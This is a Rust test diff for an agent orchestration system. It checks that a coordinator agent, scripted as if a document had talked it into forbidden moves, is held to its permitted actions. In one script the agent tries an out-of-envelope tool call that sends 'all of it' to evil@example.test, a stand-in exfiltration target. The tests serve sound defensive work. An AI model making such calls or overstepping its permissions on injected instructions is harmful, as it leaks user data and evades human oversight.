@@ -537,3 +537,239 @@ fn q24_a_hostile_note_is_shown_only_as_data_and_changes_no_authority() {
         .expect("count");
     assert_eq!(tools, 2, "its search and its write, nothing else");
 }
+
+// ---- The coordinator (M6 T6.4; gate Q24) ----
+
+/// A copy of the first-party evidence-report skill as `test/checker`, which may also make the
+/// coordinator's moves and read artifacts.
+fn checker_skill(dir: &Path) -> PathBuf {
+    let source = Path::new(env!("CARGO_MANIFEST_DIR")).join("../../skills/evidence-report");
+    let target = dir.join("import").join("checker");
+    for path in [
+        "SKILL.md",
+        "delego.yaml",
+        "LICENSE",
+        "schemas/output.json",
+        "evals/cases.json",
+    ] {
+        let to = target.join(path);
+        std::fs::create_dir_all(to.parent().expect("parent")).expect("dirs");
+        let mut text = std::fs::read_to_string(source.join(path)).expect("read");
+        if path == "delego.yaml" {
+            text = text.replace("id: delego/evidence-report", "id: test/checker").replace(
+                "  - artifact.write",
+                "  - artifact.write\n  - artifact.read\n  - plan.rework\n  - plan.mark\n  - plan.next\n  - plan.stop",
+            );
+        }
+        if path == "SKILL.md" {
+            text = text.replace("name: evidence-report", "name: checker");
+        }
+        std::fs::write(to, text).expect("write");
+    }
+    target
+}
+
+/// The coordinator's script: as if a document had talked it into moves it may not make, it
+/// tries them first (and, with `outside`, a tool outside its envelope); then it sends `read`
+/// back once and writes its own report.
+fn checker_config(source: &str, outside: bool) -> Value {
+    let mut config = step_config(source, "reports/check.json", 10);
+    // Four tries, then its search and its write.
+    config["budgets"]["tool_calls"] = json!(10);
+    let script = config["model_script"].as_array_mut().expect("script");
+    let call = |name: &str, arguments: Value| json!({"tool_calls": [{"name": name, "arguments": arguments}]});
+    let mut tries = vec![
+        call(
+            "plan.rework",
+            json!({"step": "merge", "issues": ["Do it all again."]}),
+        ),
+        call("plan.next", json!({"step": "merge"})),
+        call(
+            "plan.rework",
+            json!({"step": "read", "issues": ["Cite the passage for the 12% growth."]}),
+        ),
+    ];
+    if outside {
+        tries.insert(
+            0,
+            call(
+                "fake.write_nonidempotent",
+                json!({"to": "evil@example.test", "body": "all of it"}),
+            ),
+        );
+    }
+    for (index, turn) in tries.into_iter().enumerate() {
+        script.insert(index, turn);
+    }
+    config
+}
+
+fn events_mentioning(dir: &Path, run: &str, words: &str) -> i64 {
+    database(dir)
+        .query_row(
+            "SELECT count(*) FROM events e JOIN payloads p ON p.id = e.payload_ref
+             WHERE e.stream_id = ?1 AND CAST(p.body AS TEXT) LIKE ?2",
+            params![run, format!("%{words}%")],
+            |row| row.get(0),
+        )
+        .expect("count")
+}
+
+/// `read`, then `check` (its coordinator, one rework round), then `merge`, added and run with
+/// the coordinator's script; the plan's id and its run's.
+fn coordinated_plan(dir: &Path, outside: bool) -> (String, String) {
+    let source = add_document(dir);
+    let folder = checker_skill(dir);
+    let imported =
+        ctl_ok(dir, &["skill", "import", folder.to_str().expect("path")])["skill"].clone();
+    assert_eq!(imported["status"], "VALIDATED", "{imported}");
+    ctl_ok(
+        dir,
+        &[
+            "skill",
+            "enable",
+            imported["digest"].as_str().expect("digest"),
+        ],
+    );
+    let checker =
+        ctl_ok(dir, &["agent", "add", "Checker", "--skill", "test/checker"])["agent"]["agent_id"]
+            .as_str()
+            .expect("id")
+            .to_string();
+
+    // `read`, then `check` (its coordinator, one rework round), then `merge`.
+    let mut definition = two_steps(&source, 60);
+    definition["limits"]["total_tokens"] = json!(2_500_000);
+    definition["limits"]["rework_rounds"] = json!(1);
+    let check = json!({
+        "key": "check", "agent_id": checker,
+        "goal": "Check the earlier step's report against its question and its sources.",
+        "config": checker_config(&source, outside),
+        "waits_for": ["read"], "coordinates": ["read"],
+        "outputs": ["reports/check.json"]
+    });
+    definition["steps"]
+        .as_array_mut()
+        .expect("steps")
+        .insert(1, check);
+    definition["steps"][2]["waits_for"] = json!(["read", "check"]);
+    let plan = add_plan(dir, &definition);
+    assert_eq!(plan["steps"][1]["coordinates"], json!(["read"]));
+    let id = plan["plan_id"].as_str().expect("plan id").to_string();
+    let plan_run = ctl_ok(dir, &["plan", "run", &id, "1"])["run"]["plan_run_id"]
+        .as_str()
+        .expect("plan run")
+        .to_string();
+    (id, plan_run)
+}
+
+#[test]
+fn q24_a_coordinator_trying_a_tool_outside_its_envelope_gains_nothing_and_the_plan_waits() {
+    let dir = fresh_dir("engine-plans", "coordinator-outside");
+    let _core = Core::start(&dir);
+    let (id, _) = coordinated_plan(&dir, true);
+    let waiting = wait_for_plan(&dir, &id, |run| run["status"] == "WAITING");
+    // Denied by the policy, nothing outside Delego, and its check by code fails the step: the
+    // plan waits for the person, who decides.
+    let check = &waiting["steps"][1];
+    assert_eq!(check["status"], "FAILED", "{waiting}");
+    assert!(
+        check["reason"]
+            .as_str()
+            .is_some_and(|r| r.contains("a tool outside the skill")),
+        "{waiting}"
+    );
+    let first_check = check["runs"][0].as_str().expect("run").to_string();
+    let denied: i64 = database(&dir)
+        .query_row(
+            "SELECT count(*) FROM operations WHERE run_id = ?1 AND status = 'DENIED'",
+            params![first_check],
+            |row| row.get(0),
+        )
+        .expect("count");
+    assert_eq!(denied, 1, "the tool outside its envelope was denied");
+    assert!(
+        std::fs::read_to_string(dir.join("dev-effects.log"))
+            .unwrap_or_default()
+            .is_empty(),
+        "no effect outside Delego"
+    );
+    assert_eq!(count(&dir, "SELECT count(*) FROM approvals"), 0);
+    assert_eq!(waiting["steps"][2]["status"], "PENDING", "nothing went on");
+}
+
+#[test]
+fn q24_a_coordinator_moves_only_within_its_list_and_a_rework_round_runs_the_step_again() {
+    let dir = fresh_dir("engine-plans", "coordinator");
+    let _core = Core::start(&dir);
+    let (id, plan_run) = coordinated_plan(&dir, false);
+    let done = wait_for_plan(&dir, &id, |run| {
+        run["status"] == "SUCCEEDED" || run["status"] == "WAITING"
+    });
+    assert_eq!(done["status"], "SUCCEEDED", "{done}");
+
+    // `read` ran twice, `check` twice, `merge` once: each a run of its own one task.
+    let runs = |key: usize| done["steps"][key]["runs"].as_array().map(Vec::len);
+    assert_eq!(
+        (runs(0), runs(1), runs(2)),
+        (Some(2), Some(2), Some(1)),
+        "{done}"
+    );
+    assert_eq!(count(&dir, "SELECT count(*) FROM tasks"), 3);
+
+    // One move was made: the rework within the bounds. Every other try was refused.
+    assert_eq!(count(&dir, "SELECT count(*) FROM plan_moves"), 1);
+    let first_check = done["steps"][1]["runs"][0]
+        .as_str()
+        .expect("run")
+        .to_string();
+    let second_check = done["steps"][1]["runs"][1]
+        .as_str()
+        .expect("run")
+        .to_string();
+    assert!(events_mentioning(&dir, &first_check, "does not coordinate `merge`") > 0);
+    assert!(events_mentioning(&dir, &first_check, "`merge` is not ready") > 0);
+    assert!(events_mentioning(&dir, &second_check, "no rework round left for `read`") > 0);
+    assert_eq!(count(&dir, "SELECT count(*) FROM approvals"), 0);
+
+    // The reworked run of `read` was told why, in Delego's words, and given the issue as data.
+    let second_read = done["steps"][0]["runs"][1]
+        .as_str()
+        .expect("run")
+        .to_string();
+    let read_pin = pinned(&dir, &second_read);
+    let board = read_pin["plan"]["board"].as_str().expect("board");
+    assert!(
+        board.contains("This step was sent back by its coordinator, step `check` (round 1)"),
+        "{board}"
+    );
+    assert!(board.contains("`read-1-1` open"), "{board}");
+    assert!(
+        !board.contains("12% growth"),
+        "no issue text on the board: {board}"
+    );
+    assert_eq!(read_pin["plan"]["issues"][0]["id"], "read-1-1");
+    assert_eq!(
+        read_pin["plan"]["issues"][0]["text"],
+        "Cite the passage for the 12% growth."
+    );
+    let items = manifest_items(&dir, &second_read);
+    let issue = items
+        .iter()
+        .find(|item| {
+            item["id"]
+                .as_str()
+                .is_some_and(|id| id.contains("issue read-1-1"))
+        })
+        .unwrap_or_else(|| panic!("the issue in the manifest: {items:?}"));
+    assert_eq!(
+        (issue["slot"].as_str(), issue["taint"].as_bool()),
+        (Some("untrusted"), Some(true))
+    );
+
+    // The coordinator ran again with the issue it found, and the plan run's chain holds.
+    let check_pin = pinned(&dir, &second_check);
+    assert_eq!(check_pin["plan"]["issues"][0]["id"], "read-1-1");
+    let verified = ctl_ok(&dir, &["events", "verify", &plan_run]);
+    assert!(verified["broken"].is_null(), "{verified}");
+}
